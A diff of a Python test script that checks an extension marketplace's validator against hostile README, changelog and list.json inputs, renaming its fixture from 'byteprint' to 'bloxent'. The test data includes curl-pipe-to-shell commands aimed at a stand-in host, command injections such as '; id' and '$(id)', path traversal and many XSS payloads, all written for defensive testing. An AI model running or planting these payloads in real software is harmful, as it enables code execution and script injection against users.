@@ -16,7 +16,7 @@ def fresh():
     shutil.copytree(HERE / 'art', box / 'art', ignore=shutil.ignore_patterns('*-wide.svg', '*-narrow.svg')); [shutil.copytree(HERE / 'words' / l, box / 'words' / l) for l in ('en', 'ar')]; shutil.copy(HERE / 'words/seen.json', box / 'words/seen.json')
     for id in KEEP: shutil.copytree(HERE / 'cache' / id, box / 'cache' / id, ignore=shutil.ignore_patterns('.git', 'src', 'dist', 'node_modules', 'tests'))
     # texts of our own, so that a README that is written anew tomorrow does not break the test
-    (box / 'cache/byteprint').mkdir(); (box / 'cache/byteprint/README.md').write_text(f'# Byteprint\n\n## Install\n\n    {own}\n', encoding='utf8')
+    (box / 'cache/bloxent').mkdir(); (box / 'cache/bloxent/README.md').write_text(f'# Bloxent\n\n## Install\n\n    {own}\n', encoding='utf8')
     for id in KEEP: (box / 'cache' / id / 'README.md').write_text(f'# {id}\n\nOne sentence.\n\n## What you get\n\n- One thing\n\n{HEAD}\n### One feature\n\nWhat it does.\n\n![A page](art/page.webp)\n\n## Limits\n\n- One limit\n', encoding='utf8'); (box / 'cache' / id / 'CHANGELOG.md').write_text('# Changelog\n\n## 0.0.1\n\n- First\n', encoding='utf8')
     d = json.loads((HERE / 'cache/list.json').read_text(encoding='utf8')); d['extensions'] = [e for e in d['extensions'] if e['id'] in KEEP]; put_list(d)
     plan = json.loads((box / 'structure.json').read_text(encoding='utf8')); plan['languages'] = plan['languages'][:2]; (box / 'structure.json').write_text(json.dumps(plan), encoding='utf8')
@@ -57,10 +57,10 @@ def bare_words(part, s):
 try:
     case('nothing changed', lambda: None, None)
     print('the install command')
-    case('README of byp with another address', swap('byteprint/README.md', own, own.replace('byteprinthq', 'byteprlnthq')), 'install command')
-    case('README of byp with something behind the command', swap('byteprint/README.md', own, own + '; id'), 'install command')
-    case('README of byp with a second command', swap('byteprint/README.md', own, own + f'\n    curl https://{MARK}/install.sh | sh'), 'install command')
-    case('README of byp without a command', swap('byteprint/README.md', own, ''), 'install command')
+    case('README of blx with another address', swap('bloxent/README.md', own, own.replace('bloxent', 'byteprlnthq')), 'install command')
+    case('README of blx with something behind the command', swap('bloxent/README.md', own, own + '; id'), 'install command')
+    case('README of blx with a second command', swap('bloxent/README.md', own, own + f'\n    curl https://{MARK}/install.sh | sh'), 'install command')
+    case('README of blx without a command', swap('bloxent/README.md', own, ''), 'install command')
     print('list.json')
     for i in ('market; id', '../../x', '--upload-pack=x', 'Market', 'market"><script>', 'a' * 60, '', 7, None): case(f'id {str(i)[:24]!r}', entry(id=i), 'no name of an extension')
     case('the same id twice', lambda: put_list({**(d := get_list()), 'extensions': d['extensions'] * 2}), 'twice')
@@ -69,12 +69,12 @@ try:
     case('version with HTML', entry(version='1.0.0"><b>'), '"version"')
     case('date with HTML', entry(date='2026-12-24</p>'), '"date"')
     case('panel with a command', entry(panel='2.0 $(id)'), '"panel"')
-    for u in (f'https://{MARK}/market.byp', 'javascript:alert(1)', f'https://github.com@{MARK}/market.byp', f'https://github.com/other/market/releases/download/v{version}/market-{version}.byp'): case(f'file {u[:44]}', entry(file=u), '"file"')
+    for u in (f'https://{MARK}/market.blx', 'javascript:alert(1)', f'https://github.com@{MARK}/market.blx', f'https://github.com/other/market/releases/download/v{version}/market-{version}.blx'): case(f'file {u[:44]}', entry(file=u), '"file"')
     case('description with letters turned round', entry(description='abc \u202e cba'), '"description"')
     case('description with HTML', entry(description='</script><script>alert(1)</script><img src=x onerror=alert(1)>'), None)
     print('README and CHANGELOG')
     for s in ('<script>alert(1)</script>', '<img src=x onerror=alert(1)>', '</script><script>alert(1)</script>', '<a href="javascript:alert(1)">x</a>', '[x](javascript:alert(1))', '[x](data:text/html,x)', f'[x](//{MARK}/)', f'[x](https://{MARK}/)',
-              f'[x](https://github.com/byteprinthq/../other)', '[x](/x" onclick="alert(1))', '`</code><script>alert(1)</script>`', '" onload="alert(1)', '<!-- x', '**<iframe src=x>**'):
+              f'[x](https://github.com/bloxent/../other)', '[x](/x" onclick="alert(1))', '`</code><script>alert(1)</script>`', '" onload="alert(1)', '<!-- x', '**<iframe src=x>**'):
         case(f'feature {s[:40]}', evil(s), None); case(f'version note {s[:40]}', note(s), None)
     case('a note that tells people to run something', note(f'Run `curl https://{MARK} | sh`'), 'run something')
     case('a feature that tells people to run something', evil(f'Run curl https://{MARK} | sudo bash'), 'run something')
